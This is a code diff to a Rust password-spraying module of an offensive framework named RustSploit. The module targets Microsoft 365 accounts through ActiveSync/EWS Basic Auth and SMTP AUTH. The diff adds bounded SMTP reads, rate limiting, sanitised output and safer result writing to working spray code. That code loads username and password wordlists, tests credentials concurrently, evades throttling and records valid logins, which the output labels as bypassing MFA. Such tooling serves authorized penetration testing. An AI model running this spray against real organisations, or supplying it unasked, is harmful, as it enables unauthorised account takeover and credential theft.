@@ -121,7 +121,7 @@ async fn try_http_basic(
     username: &str,
     password: &str,
 ) -> Result<(u16, Option<String>, bool)> {
-    let creds = format!("{}:{}", username, password);
+    let creds = format!("{username}:{password}");
     let encoded = general_purpose::STANDARD.encode(creds.as_bytes());
 
     let resp = client
@@ -156,24 +156,10 @@ async fn try_http_basic(
             || (!is_as && (ctype.contains("xml") || ctype.contains("soap")))
         {
             authed_signature = true;
-        } else {
+        } else if is_as {
             // For ActiveSync, a 200 is only proof when the protocol headers are
-            // present. The old fallback sniffed the body for "<" / "Envelope" /
-            // "ActiveSync", which a captive portal or proxy error page containing
-            // any of those words satisfies — turning a non-M365 200 into a
-            // "valid credential". For the EWS/SOAP branch the header check above
-            // already establishes the content type; nothing else is accepted.
-            if !is_as {
-                authed_signature = matches!(
-                    crate::utils::network::header_string(hdrs, "content-type")
-                        .to_lowercase()
-                        .as_str(),
-                    c if c.contains("xml") || c.contains("soap")
-                );
-            } else {
-                tracing::debug!("m365: 200 without MS-ASProtocol* headers — signature unconfirmed");
-                authed_signature = false;
-            }
+            // present; captive portal or proxy pages must not pass as valid creds.
+            tracing::debug!("m365: 200 without MS-ASProtocol* headers — signature unconfirmed");
         }
     }
 
@@ -194,7 +180,7 @@ async fn cancellable_sleep(ctx: &crate::module::ModuleCtx, dur: Duration) {
 /// Render the optional X-MS-Diagnostics header for display.
 fn diag_str(diag: &Option<String>) -> String {
     match diag {
-        Some(d) => d.clone(),
+        Some(d) => crate::utils::sanitize::scrub_stored_text(d),
         None => "<none>".to_string(),
     }
 }
@@ -282,21 +268,54 @@ fn is_throttled(status: u16, diag: &Option<String>) -> bool {
 // SMTP Spray Logic
 // ============================================================================
 
+/// Read one LF-terminated SMTP line bounded to `max_bytes` so a hostile server
+/// cannot exhaust memory.
+fn read_smtp_line_capped<R: std::io::BufRead>(reader: &mut R, max_bytes: usize) -> Result<String> {
+    let mut buf = Vec::with_capacity(256);
+    let mut total = 0usize;
+    loop {
+        let available = reader.fill_buf()?;
+        if available.is_empty() {
+            break;
+        }
+        let newline_pos = available.iter().position(|&b| b == b'\n');
+        let take = match newline_pos {
+            Some(idx) => idx + 1,
+            None => available.len(),
+        };
+        let remaining = max_bytes.saturating_sub(total);
+        if remaining == 0 {
+            return Err(anyhow!("SMTP response line exceeded {max_bytes} bytes"));
+        }
+        let copy_len = take.min(remaining);
+        if let Some(slice) = available.get(..copy_len) {
+            buf.extend_from_slice(slice);
+        }
+        reader.consume(copy_len);
+        total += copy_len;
+        if newline_pos.is_some() && copy_len == take {
+            break;
+        }
+        if total >= max_bytes {
+            return Err(anyhow!("SMTP response line exceeded {max_bytes} bytes"));
+        }
+    }
+    Ok(String::from_utf8_lossy(&buf).into_owned())
+}
+
 /// Attempt SMTP AUTH LOGIN via STARTTLS on smtp.office365.com:587.
 fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bool> {
-    use std::io::{BufRead, BufReader, Write};
-    use std::net::TcpStream;
+    use std::io::{BufReader, Write};
+    use std::net::{TcpStream, ToSocketAddrs};
 
-    let addr = format!("{}:{}", SMTP_HOST, SMTP_PORT);
+    const MAX_SMTP_LINE: usize = 4096;
+    let addr = crate::utils::network::format_host_port(SMTP_HOST, SMTP_PORT);
     let timeout = Duration::from_secs(timeout_secs);
 
-    let socket_addr = addr.parse::<std::net::SocketAddr>().or_else(|e| {
-        tracing::debug!("SMTP addr parse failed ({e:#}), falling back to DNS");
-        use std::net::ToSocketAddrs;
-        addr.to_socket_addrs()?
-            .next()
-            .ok_or_else(|| anyhow!("DNS resolution failed for {}", SMTP_HOST))
-    })?;
+    let socket_addr = addr
+        .to_socket_addrs()?
+        .next()
+        .ok_or_else(|| anyhow!("DNS resolution failed for {}", SMTP_HOST))?;
 
     let stream = crate::utils::blocking_tcp_connect(&socket_addr, timeout)?;
     stream.set_read_timeout(Some(timeout))?;
@@ -306,8 +325,7 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
     let mut writer: &TcpStream = &stream;
 
     // Read banner
-    let mut line = String::new();
-    reader.read_line(&mut line)?;
+    let line = read_smtp_line_capped(&mut reader, MAX_SMTP_LINE)?;
     if !line.starts_with("220") {
         return Err(anyhow!("No 220 banner from SMTP server"));
     }
@@ -318,13 +336,13 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
 
     // Read EHLO response
     loop {
-        let mut resp = String::new();
-        reader.read_line(&mut resp)?;
+        let resp = read_smtp_line_capped(&mut reader, MAX_SMTP_LINE)?;
         if resp.starts_with("250 ") {
             break;
         }
         if !resp.starts_with("250") {
-            return Err(anyhow!("Unexpected EHLO response: {}", resp.trim()));
+            let safe = crate::utils::sanitize::scrub_stored_text(resp.trim());
+            return Err(anyhow!("Unexpected EHLO response: {safe}"));
         }
     }
 
@@ -332,8 +350,7 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
     writer.write_all(b"STARTTLS\r\n")?;
     writer.flush()?;
 
-    let mut starttls_resp = String::new();
-    reader.read_line(&mut starttls_resp)?;
+    let starttls_resp = read_smtp_line_capped(&mut reader, MAX_SMTP_LINE)?;
     if !starttls_resp.starts_with("220") {
         return Err(anyhow!("STARTTLS not supported"));
     }
@@ -348,9 +365,8 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
         .connect(SMTP_HOST, stream)
         .context("TLS handshake failed")?;
 
-    // `BufReader` over a mutable borrow of the TLS stream gives us `read_line`
-    // while still allowing writes via `get_mut()` (since `&mut TlsStream`
-    // implements both `Read` and `Write`).
+    // `BufReader` over a mutable borrow of the TLS stream gives us capped line
+    // reads while still allowing writes via `get_mut()`.
     let mut tls_reader = BufReader::new(&mut tls_stream);
 
     // EHLO again over TLS
@@ -358,8 +374,7 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
     std::io::Write::flush(tls_reader.get_mut())?;
 
     loop {
-        let mut resp = String::new();
-        tls_reader.read_line(&mut resp)?;
+        let resp = read_smtp_line_capped(&mut tls_reader, MAX_SMTP_LINE)?;
         if resp.starts_with("250 ") {
             break;
         }
@@ -372,8 +387,7 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
     std::io::Write::write_all(tls_reader.get_mut(), b"AUTH LOGIN\r\n")?;
     std::io::Write::flush(tls_reader.get_mut())?;
 
-    let mut prompt = String::new();
-    tls_reader.read_line(&mut prompt)?;
+    let prompt = read_smtp_line_capped(&mut tls_reader, MAX_SMTP_LINE)?;
     if !prompt.starts_with("334") {
         return Ok(false);
     }
@@ -383,8 +397,7 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
     std::io::Write::write_all(tls_reader.get_mut(), format!("{}\r\n", user_b64).as_bytes())?;
     std::io::Write::flush(tls_reader.get_mut())?;
 
-    let mut prompt2 = String::new();
-    tls_reader.read_line(&mut prompt2)?;
+    let prompt2 = read_smtp_line_capped(&mut tls_reader, MAX_SMTP_LINE)?;
     if !prompt2.starts_with("334") {
         return Ok(false);
     }
@@ -394,8 +407,7 @@ fn try_smtp_auth(username: &str, password: &str, timeout_secs: u64) -> Result<bo
     std::io::Write::write_all(tls_reader.get_mut(), format!("{}\r\n", pass_b64).as_bytes())?;
     std::io::Write::flush(tls_reader.get_mut())?;
 
-    let mut auth_resp = String::new();
-    tls_reader.read_line(&mut auth_resp)?;
+    let auth_resp = read_smtp_line_capped(&mut tls_reader, MAX_SMTP_LINE)?;
 
     // 235 = success
     if auth_resp.starts_with("235") {
@@ -492,7 +504,7 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         || host.ends_with(".office365.com")
         || host.ends_with(".outlook.com")
         || host.ends_with(".onmicrosoft.com");
-    if !is_m365_endpoint {
+    if !ctx.prompt_only && !is_m365_endpoint {
         let mut outcome = ModuleOutcome::ok();
         outcome.findings.push(Finding {
             target: target.to_string(),
@@ -589,9 +601,24 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         }
     };
 
-    // --- Load wordlists ---
-    let users = load_lines(&users_file)?;
-    let passwords = load_lines(&pass_file)?;
+    // --- Load wordlists (off the async runtime) ---
+    if ctx.prompt_only {
+        return Ok(ModuleOutcome::ok());
+    }
+    if ctx.is_cancelled() {
+        return Ok(ModuleOutcome::ok());
+    }
+
+    let users_file_owned = users_file.clone();
+    let pass_file_owned = pass_file.clone();
+    let (users, passwords) =
+        tokio::task::spawn_blocking(move || -> Result<(Vec<String>, Vec<String>)> {
+            let users = load_lines(&users_file_owned)?;
+            let passwords = load_lines(&pass_file_owned)?;
+            Ok((users, passwords))
+        })
+        .await
+        .context("wordlist loader task failed")??;
 
     if users.is_empty() {
         return Err(anyhow!("User list is empty"));
@@ -667,11 +694,10 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
             let sem = semaphore.clone();
             let throttled = throttled.clone();
             let client = client.clone();
+            let limiter = ctx.limiter.clone();
+            let module_path = ctx.module_path.clone();
             let user = user.clone();
             let password = job_password.clone();
-            let mode = mode;
-            let verbose = verbose;
-            let timeout_secs = timeout_secs;
 
             let handle = tokio::spawn(async move {
                 // SemaphorePermit is a Drop guard held for the whole attempt.
@@ -682,6 +708,7 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
                         return (Vec::new(), Vec::new());
                     }
                 };
+                limiter.acquire(&module_path, "outlook.office365.com").await;
                 let mut round_hits: Vec<SprayHit> = Vec::new();
                 // (user, protocol, error) triples for transport-level failures.
                 let mut round_errors: Vec<(String, String, String)> = Vec::new();
@@ -976,7 +1003,7 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
         }
 
         // Save to file
-        save_results(&hits, &output_file)?;
+        save_results(&hits, &output_file).await?;
     }
 
     // --- Build outcome ---
@@ -1032,40 +1059,41 @@ pub(crate) async fn run(ctx: &ModuleCtx) -> Result<ModuleOutcome> {
 // Save Results
 // ============================================================================
 
-fn save_results(hits: &[SprayHit], path: &str) -> Result<()> {
-    use std::io::Write;
-    use std::os::unix::fs::OpenOptionsExt;
+async fn save_results(hits: &[SprayHit], path: &str) -> Result<()> {
+    use std::fmt::Write as _;
 
-    let mut opts = std::fs::OpenOptions::new();
-    opts.write(true).create(true).truncate(true);
-    opts.mode(0o600);
-    let mut file = opts.open(path).context("Failed to open output file")?;
-    use std::os::unix::fs::PermissionsExt;
-    // mode(0o600) only applies at creation; tighten an existing file too.
-    if let Err(e) = file.set_permissions(std::fs::Permissions::from_mode(0o600)) {
-        crate::meprintln!("[!] could not tighten output file permissions to 0600: {e}");
-    }
-
-    writeln!(file, "# M365 ActiveSync/EWS Password Spray Results")?;
-    writeln!(file, "# Generated by RustSploit")?;
+    let mut content = String::new();
+    writeln!(content, "# M365 ActiveSync/EWS Password Spray Results")?;
+    writeln!(content, "# Generated by RustSploit")?;
     writeln!(
-        file,
+        content,
         "# WARNING: These credentials bypass MFA via legacy Basic Auth"
     )?;
-    writeln!(file, "# Total: {} valid credentials found", hits.len())?;
-    writeln!(file)?;
+    writeln!(content, "# Total: {} valid credentials found", hits.len())?;
+    writeln!(content)?;
     writeln!(
-        file,
+        content,
         "# Format: endpoint | username:password | status | detail"
     )?;
 
     for hit in hits {
-        writeln!(
-            file,
-            "{} | {}:{} | {} | {}",
-            hit.endpoint, hit.username, hit.password, hit.status, hit.detail
-        )?;
+        let ep = &hit.endpoint;
+        let user = &hit.username;
+        let pass = &hit.password;
+        let status = hit.status;
+        let detail = &hit.detail;
+        writeln!(content, "{ep} | {user}:{pass} | {status} | {detail}")?;
     }
+
+    let path_owned = path.to_string();
+    tokio::task::spawn_blocking(move || {
+        crate::utils::persistence::atomic_write_private(
+            std::path::Path::new(&path_owned),
+            content.as_bytes(),
+        )
+    })
+    .await
+    .context("save_results task failed")??;
 
     crate::mprintln!("{}", format!("[+] Results saved to: {}", path).green());
     Ok(())
